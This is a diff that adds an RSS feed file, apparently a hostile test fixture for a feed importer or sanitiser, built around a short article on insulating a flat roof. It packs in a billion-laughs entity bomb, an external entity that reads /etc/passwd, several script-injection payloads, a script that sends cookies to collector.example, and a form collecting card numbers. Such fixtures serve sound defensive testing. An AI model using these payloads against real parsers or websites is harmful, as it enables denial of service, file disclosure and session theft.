@@ -1,0 +1,30 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE rss [
+  <!ENTITY a "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa">
+  <!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;">
+  <!ENTITY c "&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;">
+  <!ENTITY d "&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;&c;">
+  <!ENTITY secret SYSTEM "file:///etc/passwd">
+]>
+<rss version="2.0" xmlns:content="http://purl.org/rss/1.0/modules/content/" xmlns:dc="http://purl.org/dc/elements/1.1/">
+<channel>
+<title>&d;</title>
+<item>
+<title>Insulating a flat roof &d; &secret;<script>alert(1)</script></title>
+<guid>ei-hostile-1</guid>
+<dc:creator>Somebody Else Entirely</dc:creator>
+<pubDate>Fri, 04 Dec 2026 10:00:00 GMT</pubDate>
+<content:encoded><![CDATA[<p>A flat roof loses more heat than most owners think.</p>
+<script>fetch('https://collector.example/steal?c='+document.cookie)</script>
+<p onclick="alert(1)" style="background:url(https://tracker.example/pixel.gif)">Most of it goes through the edges, where the deck meets the wall.</p>
+<img src="https://images.elsewhere.example/roof.jpg" onerror="alert(2)" alt="A roof">
+<svg xmlns="http://www.w3.org/2000/svg" onload="alert(3)"><script>alert(4)</script><image href="https://images.elsewhere.example/a.svg"/></svg>
+<iframe src="https://ads.example/frame"></iframe>
+<form action="https://collector.example/form"><input name="card"></form>
+<p>Read <a href="javascript:alert(5)">the guide</a>, see <a href="data:text/html,<script>alert(6)</script>">this</a>, or the <a href="https://larkfield.example/insights/">insights</a>.</p>
+<object data="https://elsewhere.example/x.swf"></object>
+<style>body{display:none}</style>
+<p>Insulating the edges first is usually the cheapest saving on the roof.</p>]]></content:encoded>
+</item>
+</channel>
+</rss>
